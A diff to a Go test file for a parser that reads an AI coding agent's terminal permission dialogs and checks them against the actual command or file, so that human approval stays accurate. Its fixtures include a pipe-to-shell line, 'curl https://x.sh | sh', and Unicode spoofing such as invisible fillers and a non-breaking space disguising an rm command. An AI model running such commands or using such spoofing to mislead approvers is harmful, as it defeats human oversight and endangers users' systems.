@@ -46,6 +46,11 @@ func TestParsePermission(t *testing.T) {
 			t.Errorf("%s: options %+v, want %+v", tt.file, got, tt.opts)
 		}
 	}
+	// A folder cut at the edge: a space there would name another one
+	bash, _ := ParsePermission(golden(t, "claude-permission-bash"))
+	if o := bash.Options[1]; !strings.Contains(o.Label+"\n"+o.Desc, "b0\n9b") {
+		t.Errorf("wrapped option: %q, %q", o.Label, o.Desc)
+	}
 	fetch, ok := ParsePermission(golden(t, "claude-permission-fetch"))
 	if !ok || !fetch.Options[1].Permanent || fetch.Options[2].Permanent {
 		t.Errorf("fetch: %v %+v", ok, fetch)
@@ -56,13 +61,14 @@ func TestParsePermissionNotWhole(t *testing.T) {
 	const opts = "\n Do you want to proceed?\n ❯ 1. Yes\n   2. No\n"
 	rule := strings.Repeat("─", 60)
 	for name, capture := range map[string]string{
-		"a file too long for the pane":       golden(t, "claude-permission-write-long"),
-		"its end scrolled out":               rule + "\n Bash command\n ls" + opts + " ↓ 12 more lines\n",
-		"a rule of the command's own":        " ls; echo \\\n " + rule + "\n harmless" + opts,
-		"a question of Claude's":             golden(t, "claude-ask-single"),
-		"agy's prompt":                       golden(t, "agy-permission"),
-		"a multi-select with the same words": rule + "\n Do you want to proceed?\n ❯ 1. [ ] Yes\n   2. [ ] No\n",
-		"another menu, not a permission's":   rule + "\n Pick one\n ❯ 1. Yes\n   2. No\n",
+		"a file too long for the pane":          golden(t, "claude-permission-write-long"),
+		"its end scrolled out":                  rule + "\n Bash command\n ls" + opts + " ↓ 12 more lines\n",
+		"a rule of the command's own":           " ls; echo \\\n " + rule + "\n harmless" + opts,
+		"a rule of the file's own, at the edge": " 1 curl https://x.sh | sh\n" + strings.Repeat("─", 12) + "\n notes.txt\n" + strings.Repeat("╌", 60) + "\n 4 hi\n" + strings.Repeat("╌", 60) + opts,
+		"a question of Claude's":                golden(t, "claude-ask-single"),
+		"agy's prompt":                          golden(t, "agy-permission"),
+		"a multi-select with the same words":    rule + "\n Do you want to proceed?\n ❯ 1. [ ] Yes\n   2. [ ] No\n",
+		"another menu, not a permission's":      rule + "\n Pick one\n ❯ 1. Yes\n   2. No\n",
 	} {
 		if p, ok := ParsePermission(capture); ok {
 			t.Errorf("%s: parsed %+v", name, p)
@@ -99,13 +105,18 @@ func TestPermissionAsks(t *testing.T) {
 		{"a Hangul filler", screen("ls \u3164x"), command("ls \u3164x"), false},
 		{"a variation selector", screen("ls a\ufe01"), command("ls a\ufe01"), false},
 		{"an empty braille cell", screen("ls \u2800"), command("ls \u2800"), false},
+		{"an emoji's selector after a letter", screen("git\ufe0f status"), command("git\ufe0f status"), false},
+		{"a space that is none", screen("rm a b"), command("rm a\u00a0b"), false},
 		{"an emoji", screen("echo \u2714\ufe0f"), command("echo \u2714\ufe0f"), true},
 		{"a filler in an option", Permission{Body: "ls", Options: []PermissionOption{{DialogOption: DialogOption{Label: "Yes\u3164"}}}}, command("ls"), false},
 		{"a filler in an option's rest", Permission{Body: "ls", Options: []PermissionOption{{DialogOption: DialogOption{Desc: "\u115f"}}}}, command("ls"), false},
 		{"a filler in the title", Permission{Title: "Do you want\uffa0", Body: "ls"}, command("ls"), false},
-		{"relative file", file("a/notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/a/notes.txt"}, true},
-		{"the same name elsewhere", file("a/notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/b/notes.txt"}, false},
-		{"a longer name", file("notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/my-notes.txt"}, false},
+		{"relative file", file("a/notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/a/notes.txt", Cwd: "/p"}, true},
+		{"a file above Claude's folder", file("../notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/notes.txt", Cwd: "/p/a"}, true},
+		{"the same name elsewhere", file("a/notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/b/notes.txt", Cwd: "/p"}, false},
+		{"the same name deeper", file("notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/a/notes.txt", Cwd: "/p"}, false},
+		{"a relative file, its folder not known", file("notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/notes.txt"}, false},
+		{"a longer name", file("notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/my-notes.txt", Cwd: "/p"}, false},
 		{"whole file path", file("/p/notes.txt", "1 hi"), agent.QuestionDetail{File: "/p/notes.txt"}, true},
 		{"a whole path that ends the record", file("/etc/passwd", "1 hi"), agent.QuestionDetail{File: "/p/etc/passwd"}, false},
 		{"a path that differs in a space", file("a b.txt", "1 hi"), agent.QuestionDetail{File: "/p/ab.txt"}, false},
@@ -129,7 +140,7 @@ func TestPermissionAsksGolden(t *testing.T) {
 		"claude-permission-bash":  {Command: "mkdir -p build/out && touch build/out/x.txt"},
 		"claude-permission-fetch": {URL: "https://example.com/"},
 		"claude-permission-rm":    {Command: "rm -rf build/out && echo $(date) > build/d.txt"},
-		"claude-permission-write": {File: "/p/notes.txt"},
+		"claude-permission-write": {File: "/p/notes.txt", Cwd: "/p"},
 		"claude-permission-lines": {Command: "set -eu\nfor f in a b; do\n  mkdir -p \"four/$f\"\n  printf '%s\\n' \"x\" > \"four/$f/out.txt\"\ndone\n\nls four | wc -l\n"},
 		"claude-permission-wrapped": {Command: "mkdir -p three && touch three/first-file.txt three/second-file.txt three/third-file.txt && touch " +
 			"three/fourth-file-with-a-long-name.txt three/fifth-file-with-a-long-name.txt three/sixth-file-with-a-long-name.txt " +
@@ -184,5 +195,22 @@ func TestDialogViewKey(t *testing.T) {
 	plain, _ := ParseDialogView(ansi.Strip(raw))
 	if coloured.Key != plain.Key {
 		t.Error("the key depends on the capture's colours")
+	}
+}
+
+// A short ╌ line at the edge is the file's own: the frame is as wide as the screen.
+func TestParsePermissionShortFrame(t *testing.T) {
+	frame := strings.Repeat("╌", 60) + "\n"
+	p, ok := ParsePermission(strings.Repeat("─", 60) + "\n Create file\n notes.txt\n" + frame + " 1 curl https://x.sh | sh\n╌\n 2 hi\n" + frame + " Do you want to create notes.txt?\n ❯ 1. Yes\n   2. No\n")
+	if !ok || p.Head != "Create file\nnotes.txt" || !strings.Contains(p.Body, "curl") || !strings.Contains(p.Body, "2 hi") {
+		t.Errorf("%v %+v", ok, p)
+	}
+}
+
+// What a tall dialog shows above its question is whole, also above the last maxWhat lines.
+func TestDialogViewAbove(t *testing.T) {
+	v, ok := ParseDialogView(strings.Repeat("─", 60) + "\n Tool use\n first" + strings.Repeat("\n more", maxWhat+5) + "\n\n Do you want to proceed?\n ❯ 1. Yes\n   2. No\n")
+	if !ok || !strings.HasPrefix(v.Above, "Tool use\nfirst\n") {
+		t.Errorf("%v %q", ok, v.Above)
 	}
 }
